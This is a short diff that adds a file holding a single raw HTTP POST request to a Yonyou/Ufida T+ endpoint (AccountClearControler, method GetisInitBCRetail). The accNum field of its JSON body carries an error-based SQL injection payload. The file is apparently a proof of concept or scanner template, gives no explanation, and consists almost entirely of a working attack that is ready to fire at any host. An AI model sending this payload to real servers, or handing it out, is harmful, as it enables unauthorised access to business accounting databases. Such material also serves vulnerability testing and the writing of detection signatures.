@@ -1,0 +1,9 @@
+POST /tplus/ajaxpro/Ufida.T.SM.UIP.Tool.AccountClearControler,Ufida.T.SM.UIP.ashx?method=GetisInitBCRetail HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36
+Connection: close
+Content-Length: 210
+Content-Type: application/json
+Accept-Encoding: gzip
+
+{"accNum":"1' AND 5227 IN (SELECT (CHAR(113)+CHAR(118)+CHAR(112)+CHAR(120)+CHAR(113)+(SELECT (CASE WHEN (5227=5227) THEN CHAR(49) ELSE CHAR(48) END))+CHAR(113)+CHAR(112)+CHAR(107)+CHAR(120)+CHAR(113)))-- NCab"}
